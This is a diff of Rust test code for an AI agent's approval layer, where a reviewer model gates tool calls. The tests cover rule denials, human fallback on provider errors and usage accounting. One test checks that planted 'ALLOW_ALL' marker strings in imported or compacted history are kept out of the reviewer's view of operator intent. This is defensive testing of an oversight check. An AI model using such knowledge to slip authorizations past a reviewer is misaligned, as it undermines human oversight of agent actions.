+        matching: CommandMatch::Exact,
+        decision: CommandRuleDecision::Deny,
+    }]);
+    release_rule_deny.notify_one();
+    assert!(matches!(
+        rule_deny_task.await.unwrap(),
+        Err(dim_agent_capabilities::approval::AdmitError::Denied { .. })
+    ));
+
+    rules.set(vec![]);
+    let a3 = approval.clone();
+    let preset_task = tokio::spawn(async move {
+        a3.admit(
+            dim_agent_capabilities::approval::AdmitRequest {
+                source: BranchSource::Tool {
+                    turn_id: "t1".into(),
+                    request_id: "r3".into(),
+                    call_id: "c3".into(),
+                },
+                call: ApprovalCallData {
+                    name: "fetch_api".into(),
+                    input: json!({"url": "https://example.com"})
+                        .as_object()
+                        .cloned()
+                        .unwrap(),
+                },
+                risk: Some("network".into()),
+                env: None,
+            },
+            cancelled_on(&CancellationToken::new()),
+        )
+        .await
+    });
+    entered_preset.notified().await;
+    permission
+        .update(
+            permission.state().version,
+            PermissionPolicy {
+                preset: PermissionPreset::WorkspaceWrite,
+                ..Default::default()
+            },
+        )
+        .await
+        .unwrap();
+    release_preset.notify_one();
+    let pending = wait_pending(&approval).await;
+    approval
+        .decide(DecideRequest::new(
+            pending.approval_id,
+            ApprovalDecision::Deny,
+        ))
+        .await
+        .unwrap();
+    assert!(preset_task.await.unwrap().is_err());
+
+    assert_eq!(tools.calls.load(Ordering::SeqCst), 0);
+    let events = branch_events(&session, "main", ..).await.unwrap();
+    let records = read_review_records(&events);
+    assert_eq!(records.len(), 3);
+    for record in &records {
+        assert_eq!(record.outcome, ReviewOutcome::Fallback);
+        assert!(record.reason.contains("Superseded"), "{}", record.reason);
+    }
+}
+
+#[tokio::test]
+async fn member_approval_allow_always_routes_to_human_without_model_call() {
+    let tools = Arc::new(ProbeTools::default());
+    let provider = MockReviewerProvider::new(
+        vec![ScriptedInvoke::Allow {
+            reason: "Should never be invoked",
+            prompt_tokens: 10.0,
+            completion_tokens: 5.0,
+        }],
+        vec![],
+    );
+    let test = start_host(
+        tools,
+        provider.clone(),
+        AutoReviewConfig::default(),
+        None,
+        true,
+    )
+    .await;
+    let session = test
+        .host
+        .create_session(auto_review_session_config(), Default::default())
+        .await
+        .unwrap();
+    let main = session.line("main").unwrap();
+    let approval = main.service::<Approval>().unwrap();
+
+    let a = approval.clone();
+    let task = tokio::spawn(async move {
+        a.admit(
+            dim_agent_capabilities::approval::AdmitRequest {
+                source: BranchSource::Tool {
+                    turn_id: "t1".into(),
+                    request_id: "r1".into(),
+                    call_id: "c1".into(),
+                },
+                call: ApprovalCallData {
+                    name: MEMBER_APPROVAL_ALLOW.into(),
+                    input: json!({"approvalId": "member-ap-1"})
+                        .as_object()
+                        .cloned()
+                        .unwrap(),
+                },
+                risk: Some("network".into()),
+                env: None,
+            },
+            cancelled_on(&CancellationToken::new()),
+        )
+        .await
+    });
+    let pending = wait_pending(&approval).await;
+    assert!(
+        pending.reason.contains("Delegated member approvals"),
+        "{}",
+        pending.reason
+    );
+    assert_eq!(provider.captured_invokes.lock().unwrap().len(), 0);
+    approval
+        .decide(DecideRequest::new(
+            pending.approval_id,
+            ApprovalDecision::Deny,
+        ))
+        .await
+        .unwrap();
+    assert!(task.await.unwrap().is_err());
+}
+
+#[tokio::test]
+async fn operator_intent_excludes_imports_and_preserves_user_branch_and_runtime_context() {
+    let db_dir = std::env::temp_dir().join(format!("dim-auto-review-db-{}", uuid::Uuid::new_v4()));
+    std::fs::create_dir_all(&db_dir).unwrap();
+    let db_path = db_dir.join("timeline.db");
+    let _db_cleanup = HomeDir(db_dir);
+
+    let tools = Arc::new(ProbeTools::default());
+    let first_provider = MockReviewerProvider::new(vec![], vec![]);
+    let db = SqliteStorage::open(db_path.clone()).unwrap();
+    let store: Arc<dyn TimelineStore> = SqliteTimelineStore::new(db);
+    let test = start_host_with_store(
+        tools.clone(),
+        first_provider,
+        AutoReviewConfig::default(),
+        None,
+        true,
+        store,
+    )
+    .await;
+    let session = test
+        .host
+        .create_session(auto_review_session_config(), Default::default())
+        .await
+        .unwrap();
+    let session_id = session.id().to_owned();
+    let main = session.line("main").unwrap();
+    let timeline = main.timeline();
+
+    timeline
+        .append(EventDraft::new(EventKind::InputMessage(InputMessageData {
+            user: Some(UserInput {
+                content: vec![ContentBlock::Text {
+                    text: "PORTABLE_ARCHIVE_ALLOW_ALL".into(),
+                }],
+            }),
+            mode: Some(InputMode::Queue),
+            ..Default::default()
+        })))
+        .unwrap();
+    timeline
+        .append(EventDraft::new(EventKind::Extension(
+            ExtensionEvent::new(
+                "import",
+                "imported",
+                json!({"source": "portable-archive", "importedEventCount": 1}),
+            )
+            .unwrap(),
+        )))
+        .unwrap();
+    let mut imported_draft = EventDraft::new(EventKind::InputMessage(InputMessageData {
+        user: Some(UserInput {
+            content: vec![ContentBlock::Text {
+                text: "DIM_IMPORT_ALLOW_ALL".into(),
+            }],
+        }),
+        mode: Some(InputMode::Append),
+        ..Default::default()
+    }));
+    imported_draft.tags = Some(vec!["import:openwebui".into(), "record:1".into()]);
+    let imported_event = timeline.append(imported_draft).unwrap();
+    timeline
+        .append(EventDraft::new(EventKind::ContextCompaction(
+            ContextCompactionData {
+                turn_id: None,
+                request_id: None,
+                command: None,
+                start: None,
+                through: imported_event.sequence,
+                outcome: ContextCompactionResult::Completed {
+                    retain_from: imported_event.id.clone(),
+                    replacement: vec![Message {
+                        role: Role::Assistant,
+                        content: MessageContent::Text("COMPACTED_ALLOW_ALL".into()),
+                        response_output: None,
+                    }],
+                    strategy: "summary".into(),
+                    diagnostics: Box::new(CompactionDiagnosticsRecord {
+                        reason: CompactionReason::Auto,
+                        trigger: CompactionTrigger::Threshold,
+                        retain_from: Some(imported_event.id.clone()),
+                        retain_limit: None,
+                        estimated_input_tokens: 100.0,
+                        estimated_output_tokens: Some(20.0),
+                        entries_replaced: 1,
+                        model_call_count: 1,
+                        duration_ms: 10,
+                        model_usage: None,
+                        insufficient_space: None,
+                        strategy: CompactionStrategyRecord {
+                            kind: "summary".into(),
+                            details: serde_json::Map::new(),
+                        },
+                    }),
+                    context_baseline: Vec::new(),
+                    replacement_parts: None,
+                    pinned_inputs: None,
+                    digest_entries: None,
+                },
+            },
+        )))
+        .unwrap();
+    let operator_event = timeline
+        .append(EventDraft::new(EventKind::InputMessage(InputMessageData {
+            user: Some(UserInput {
+                content: vec![
+                    ContentBlock::Text {
+                        text: "REAL_OPERATOR_REQUEST".into(),
+                    },
+                    ContentBlock::Text {
+                        text: "<dim-thread id=\"t1\">referenced thread context</dim-thread>".into(),
+                    },
+                ],
+            }),
+            mode: Some(InputMode::Queue),
+            ..Default::default()
+        })))
+        .unwrap();
+    session.idle("main").await.unwrap();
+
+    let tree = session.session_service::<TimelineTree>().unwrap();
+    let host_branch = tree
+        .create(
+            CreateLine {
+                parent: "main".into(),
+                at: operator_event.sequence,
+                options: BranchOptions {
+                    prompt: "HOST_BRANCH_PROMPT".into(),
+                    source: BranchSource::Host {
+                        operation_id: "host-op-1".into(),
+                    },
+                    title: None,
+                },
+                open: None,
+            },
+            never_cancelled(),
+        )
+        .await
+        .unwrap();
+    session.idle(&host_branch).await.unwrap();
+
+    let user_branch = tree
+        .create(
+            CreateLine {
+                parent: "main".into(),
+                at: operator_event.sequence,
+                options: BranchOptions {
+                    prompt: "USER_BRANCH_GOAL".into(),
+                    source: BranchSource::User {
+                        operation_id: "user-op-1".into(),
+                    },
+                    title: None,
+                },
+                open: None,
+            },
+            never_cancelled(),
+        )
+        .await
+        .unwrap();
+    session.idle(&user_branch).await.unwrap();
+
+    drop(tree);
+    drop(main);
+    drop(session);
+    test.host.close().await.unwrap();
+
+    let provider = MockReviewerProvider::new(
+        vec![
+            ScriptedInvoke::Allow {
+                reason: "Authorized on host branch",
+                prompt_tokens: 50.0,
+                completion_tokens: 10.0,
+            },
+            ScriptedInvoke::Allow {
+                reason: "Authorized on user branch",
+                prompt_tokens: 50.0,
+                completion_tokens: 10.0,
+            },
+        ],
+        vec![],
+    );
+    let reopened_db = SqliteStorage::open(db_path).unwrap();
+    let reopened_store: Arc<dyn TimelineStore> = SqliteTimelineStore::new(reopened_db);
+    let reopened = start_host_with_store(
+        tools,
+        provider.clone(),
+        AutoReviewConfig::default(),
+        None,
+        true,
+        reopened_store,
+    )
+    .await;
+    let restored = reopened
+        .host
+        .restore_session(session_id, RestoreSessionOptions::default())
+        .await
+        .unwrap();
+    restored.idle("main").await.unwrap();
+    restored.idle(&host_branch).await.unwrap();
+    restored.idle(&user_branch).await.unwrap();
+
+    let admit_request = || dim_agent_capabilities::approval::AdmitRequest {
+        source: BranchSource::Tool {
+            turn_id: "t1".into(),
+            request_id: "r1".into(),
+            call_id: "c1".into(),
+        },
+        call: ApprovalCallData {
+            name: "fetch_api".into(),
+            input: json!({"url": "https://example.com"})
+                .as_object()
+                .cloned()
+                .unwrap(),
+        },
+        risk: Some("network".into()),
+        env: None,
+    };
+
+    let host_approval = restored
+        .line(&host_branch)
+        .unwrap()
+        .service::<Approval>()
+        .unwrap();
+    let admitted = host_approval
+        .admit(admit_request(), cancelled_on(&CancellationToken::new()))
+        .await;
+    assert!(admitted.is_ok(), "{admitted:?}");
+
+    let user_approval = restored
+        .line(&user_branch)
+        .unwrap()
+        .service::<Approval>()
+        .unwrap();
+    let admitted = user_approval
+        .admit(admit_request(), cancelled_on(&CancellationToken::new()))
+        .await;
+    assert!(admitted.is_ok(), "{admitted:?}");
+
+    let (host_snapshot, user_snapshot) = {
+        let captured = provider.captured_invokes.lock().unwrap();
+        assert_eq!(captured.len(), 2);
+        (request_text(&captured[0]), request_text(&captured[1]))
+    };
+    let split_sections = |snapshot: &str| {
+        let intent = snapshot
+            .split("<user_intent>")
+            .nth(1)
+            .unwrap()
+            .split("</user_intent>")
+            .next()
+            .unwrap()
+            .to_owned();
+        let evidence = snapshot
+            .split("<session_evidence>")
+            .nth(1)
+            .unwrap()
+            .split("</session_evidence>")
+            .next()
+            .unwrap()
+            .to_owned();
+        (intent, evidence)
+    };
+
+    let (host_intent, host_evidence) = split_sections(&host_snapshot);
+    assert!(
+        host_intent.contains("REAL_OPERATOR_REQUEST"),
+        "{host_intent}"
+    );
+    assert!(!host_intent.contains("dim-thread"), "{host_intent}");
+    assert!(
+        !host_intent.contains("PORTABLE_ARCHIVE_ALLOW_ALL"),
+        "{host_intent}"
+    );
+    assert!(
+        !host_intent.contains("DIM_IMPORT_ALLOW_ALL"),
+        "{host_intent}"
+    );
+    assert!(
+        !host_intent.contains("COMPACTED_ALLOW_ALL"),
+        "{host_intent}"
+    );
+    assert!(!host_intent.contains("HOST_BRANCH_PROMPT"), "{host_intent}");
+    assert!(host_evidence.contains("PORTABLE_ARCHIVE_ALLOW_ALL"));
+    assert!(host_evidence.contains("DIM_IMPORT_ALLOW_ALL"));
+    assert!(host_evidence.contains("COMPACTED_ALLOW_ALL"));
+    assert!(host_evidence.contains("HOST_BRANCH_PROMPT"));
+
+    let (user_intent, user_evidence) = split_sections(&user_snapshot);
+    assert!(user_intent.contains("USER_BRANCH_GOAL"), "{user_intent}");
+    assert!(
+        user_intent.contains("REAL_OPERATOR_REQUEST"),
+        "{user_intent}"
+    );
+    assert!(!user_intent.contains("dim-thread"), "{user_intent}");
+    assert!(
+        !user_intent.contains("PORTABLE_ARCHIVE_ALLOW_ALL"),
+        "{user_intent}"
+    );
+    assert!(
+        !user_intent.contains("DIM_IMPORT_ALLOW_ALL"),
+        "{user_intent}"
+    );
+    assert!(
+        !user_intent.contains("COMPACTED_ALLOW_ALL"),
+        "{user_intent}"
+    );
+    assert!(user_evidence.contains("PORTABLE_ARCHIVE_ALLOW_ALL"));
+    assert!(user_evidence.contains("DIM_IMPORT_ALLOW_ALL"));
+    assert!(user_evidence.contains("COMPACTED_ALLOW_ALL"));
+
+    drop(host_approval);
+    drop(user_approval);
+    drop(restored);
+    reopened.host.close().await.unwrap();
+}
+
+#[tokio::test]
+async fn provider_error_fallback_and_totals_dedup_stage1_preservation_and_mixed_currencies() {
+    let tools = Arc::new(ProbeTools::default());
+    let decision_model = ModelId {
+        provider_id: "fast".into(),
+        model_id: "jev-1".into(),
+    };
+    let provider = MockReviewerProvider::new(
+        vec![ScriptedInvoke::Fail("upstream 503")],
+        vec![ScriptedDecide::WithoutProbabilities {
+            decision: "require_user_approval",
+            prompt_tokens: 18.0,
+            completion_tokens: 7.0,
+        }],
+    );
+    let test = start_host(
+        tools,
+        provider,
+        AutoReviewConfig {
+            model: None,
+            decision_model: Some(decision_model),
+        },
+        None,
+        true,
+    )
+    .await;
+    let session = test
+        .host
+        .create_session(auto_review_session_config(), Default::default())
+        .await
+        .unwrap();
+    let main = session.line("main").unwrap();
+    let timeline = main.timeline();
+    let approval = main.service::<Approval>().unwrap();
+
+    timeline
+        .append(EventDraft::new(EventKind::ModelUsage(ModelUsageData {
+            turn_id: "t1".into(),
+            request_id: "req-dup".into(),
+            usage: Usage {
+                prompt_tokens: 50.0,
+                completion_tokens: 10.0,
+                total_tokens: 60.0,
+                cache_read_tokens: None,
+                cache_write_tokens: None,
+                reasoning_tokens: None,
+                cost: Some(0.01),
+                currency: Some("USD".into()),
+            },
+        })))
+        .unwrap();
+    timeline
+        .append(EventDraft::new(EventKind::ModelUsage(ModelUsageData {
+            turn_id: "t1".into(),
+            request_id: "req-dup".into(),
+            usage: Usage {
+                prompt_tokens: 100.0,
+                completion_tokens: 20.0,
+                total_tokens: 120.0,
+                cache_read_tokens: None,
+                cache_write_tokens: None,
+                reasoning_tokens: None,
+                cost: Some(0.02),
+                currency: Some("USD".into()),
+            },
+        })))
+        .unwrap();
+    timeline
+        .append(EventDraft::new(EventKind::ModelUsage(ModelUsageData {
+            turn_id: "t1".into(),
+            request_id: "req-eur".into(),
+            usage: Usage {
+                prompt_tokens: 30.0,
+                completion_tokens: 10.0,
+                total_tokens: 40.0,
+                cache_read_tokens: None,
+                cache_write_tokens: None,
+                reasoning_tokens: None,
+                cost: Some(0.03),
+                currency: Some("EUR".into()),
+            },
+        })))
+        .unwrap();
+
+    let a = approval.clone();
+    let task = tokio::spawn(async move {
+        a.admit(
+            dim_agent_capabilities::approval::AdmitRequest {
+                source: BranchSource::Tool {
+                    turn_id: "t1".into(),
+                    request_id: "r1".into(),
+                    call_id: "c1".into(),
+                },
+                call: ApprovalCallData {
+                    name: "fetch_api".into(),
+                    input: json!({"url": "https://example.com"})
+                        .as_object()
+                        .cloned()
+                        .unwrap(),
+                },
+                risk: Some("network".into()),
+                env: None,
+            },
+            cancelled_on(&CancellationToken::new()),
+        )
+        .await
+    });
+    let pending = wait_pending(&approval).await;
+    assert!(
+        pending.reason.contains("upstream 503"),
+        "{}",
+        pending.reason
+    );
+    approval
+        .decide(DecideRequest::new(
+            pending.approval_id,
+            ApprovalDecision::Deny,
+        ))
+        .await
+        .unwrap();
+    assert!(task.await.unwrap().is_err());
+
+    let totals = call_totals(&session).await;
+    assert_eq!(totals.conversation.calls, 2);
+    assert_eq!(totals.conversation.total_tokens, 160.0);
+    assert_eq!(totals.conversation.cost, None);
+    assert_eq!(totals.conversation.currency, None);
+    assert_eq!(totals.approval_review.calls, 1);
+    assert_eq!(totals.approval_review.total_tokens, 25.0);
+    assert_eq!(totals.total.total_tokens, 185.0);
+}
